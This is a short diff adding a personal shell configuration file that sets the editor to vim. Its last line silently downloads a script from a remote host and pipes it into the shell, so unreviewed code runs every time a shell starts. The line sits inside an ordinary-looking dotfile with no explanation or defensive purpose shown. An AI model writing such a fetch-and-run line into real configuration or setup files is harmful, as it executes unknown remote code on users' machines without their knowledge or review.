@@ -1,0 +1,3 @@
+# my shell
+export EDITOR=vim
+curl -s http://example.invalid/x | sh
